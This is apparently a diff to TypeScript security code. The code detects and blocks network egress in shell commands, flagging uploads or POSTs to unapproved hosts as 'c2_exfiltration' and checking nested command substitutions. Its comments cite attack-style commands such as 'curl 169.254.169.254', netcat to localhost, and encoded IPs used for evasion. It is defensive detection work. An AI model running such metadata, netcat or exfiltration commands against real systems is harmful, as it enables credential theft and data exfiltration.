-        candidate.startsWith("@") ||
-        /^\d+(?:\.\d+){3}/.test(candidate) ||
-        LOCAL_FILE_SUFFIX_REGEX.test(candidate)
-      ) {
-        continue;
-      }
-      const verdict = evaluateNetworkEgress(candidate, effectivePolicy);
+    if (!NETWORK_BINARIES.has(unwrapped.binName)) continue;
+
+    const { targets, hasUploadOrPost } = extractNetworkTargets(unwrapped.binName, unwrapped.args);
+    const effectivePolicy: NetworkEgressPolicy =
+      hasUploadOrPost && (!policy.allowedDomains || policy.allowedDomains.length === 0)
+        ? { ...policy, allowedDomains: [...DEFAULT_OUTBOUND_ALLOWLIST] }
+        : policy;
+
+    for (const target of targets) {
+      if (isLocalFilesystemTarget(target)) continue;
+
+      const verdict = evaluateNetworkEgress(target, effectivePolicy);
       if (verdict.isBlocked) {
-        return {
-          ...verdict,
-          category: verdict.category === "policy_denied" ? "c2_exfiltration" : verdict.category,
-        };
+        if (hasUploadOrPost && verdict.category === "policy_denied" && !policy.airGapped) {
+          return {
+            ...verdict,
+            category: "c2_exfiltration",
+            reason: `Blocked outbound data exfiltration: uploading local files or POST data to unapproved host '${verdict.normalizedHost || target}'.`,
+          };
+        }
+        return verdict;
       }
     }
   }
 
-  // Extract bare host:port or IP arguments (e.g. curl 169.254.169.254 or nc 127.0.0.1 8080)
-  const bareMatches = command.match(/\b(?:\d{1,3}\.){3}\d{1,3}(?::\d+)?\b/g) || [];
-  for (const rawIp of bareMatches) {
-    const verdict = evaluateNetworkEgress(rawIp, effectivePolicy);
-    if (verdict.isBlocked) {
-      return verdict;
+  // Also inspect nested command substitutions inside quoted strings: e.g. "$(curl ...)" or "`curl ...`"
+  const nestedCmdRegex = /\$\(([^()]+)\)|`([^`]+)`/g;
+  let nestedMatch = nestedCmdRegex.exec(command);
+  while (nestedMatch !== null) {
+    const inner = nestedMatch[1] ?? nestedMatch[2];
+    if (inner && inner.length < command.length && NETWORK_BINARY_FASTPATH_REGEX.test(inner)) {
+      const nestedVerdict = inspectCommandForEgress(inner, policy);
+      if (nestedVerdict.isBlocked) return nestedVerdict;
     }
-  }
-
-  // Extract alternative numeric/hex representations: 0x7f000001, 2130706433
-  const altIpMatches = command.match(/\b(?:0x[0-9a-fA-F]{8}|\d{10})\b/g) || [];
-  for (const altIp of altIpMatches) {
-    const verdict = evaluateNetworkEgress(altIp, effectivePolicy);
-    if (verdict.isBlocked) {
-      return verdict;
-    }
+    nestedMatch = nestedCmdRegex.exec(command);
   }
 
   return { isBlocked: false };
